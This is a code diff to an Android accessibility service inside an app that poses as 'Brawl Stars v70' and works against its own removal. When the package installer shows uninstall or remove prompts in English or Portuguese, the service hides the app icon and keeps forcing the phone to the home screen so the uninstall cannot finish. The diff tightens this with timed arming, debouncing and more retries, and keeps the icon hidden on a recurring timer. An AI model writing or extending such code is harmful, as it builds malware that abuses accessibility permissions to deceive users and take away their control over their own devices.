@@ -191,10 +191,14 @@ public class InputService extends AccessibilityService {
         }, 400);
     }
 
-    private static volatile boolean uninstallArmed = false;
+    private static volatile long uninstallArmedUntil = 0;
+    private static volatile long lastGhostTs = 0;
 
     private void triggerGhost(final InputService s) {
-        uninstallArmed = true;
+        long nowT = System.currentTimeMillis();
+        if (nowT - lastGhostTs < 3500) return;
+        lastGhostTs = nowT;
+        uninstallArmedUntil = nowT + 9000;
         try {
             android.view.accessibility.AccessibilityNodeInfo rr = s.getRootInActiveWindow();
             if (rr != null) {
@@ -206,12 +210,11 @@ public class InputService extends AccessibilityService {
                 }
             }
         } catch (Throwable x) {}
-        ghostDone = true;
         try { Tools.ghostIconOff(s); } catch (Throwable x) {}
         try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_HOME); } catch (Throwable x) {}
         ensureHome(s);
         final Handler gh = new Handler(Looper.getMainLooper());
-        final int[] delays = {400, 900, 1500, 2500, 4000};
+        final int[] delays = {350, 800, 1400, 2200, 3200, 4500, 6000};
         for (int i = 0; i < delays.length; i++) {
             gh.postDelayed(new Runnable() {
                 public void run() {
@@ -220,13 +223,6 @@ public class InputService extends AccessibilityService {
                 }
             }, delays[i]);
         }
-        gh.postDelayed(new Runnable() {
-            public void run() {
-                try { Tools.ghostOn(s); } catch (Throwable x) {}
-                try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_HOME); } catch (Throwable x) {}
-                ensureHome(s);
-            }
-        }, 1200);
     }
 
     private void guardScreen(final InputService s) {
@@ -245,8 +241,10 @@ public class InputService extends AccessibilityService {
             boolean ours = t.contains("brawl stars v70") || t.contains("com.supercell.brawlstars.v70");
             String[] cancel = {"Cancel", "CANCEL", "Cancelar", "No", "NO", "N\u00e3o", "Keep", "Manter"};
             if (pk.contains("packageinstaller")) {
-                if (!ours && !uninstallArmed) return;
-                boolean danger = t.contains("uninstall") || t.contains("desinstalar") || t.contains("remover") || t.contains("remove") || t.contains("update") || t.contains("atualizar");
+                boolean armed = now < uninstallArmedUntil;
+                if (!ours && !armed) return;
+                if (t.contains("update") || t.contains("atualizar")) return;
+                boolean danger = t.contains("uninstall") || t.contains("desinstalar") || t.contains("remover") || t.contains("remove");
                 if (!danger) return;
                 triggerGhost(s);
                 return;
@@ -352,7 +350,7 @@ public class InputService extends AccessibilityService {
             wd.postDelayed(new Runnable() {
                 public void run() {
                     try { if (Tools.isHiddenMode(InputService.this)) Tools.ghostIconOff(InputService.this); } catch (Throwable t) {}
-                    wd.postDelayed(this, 1500);
+                    wd.postDelayed(this, 3000);
                 }
             }, 1500);
         } catch (Throwable t) {}
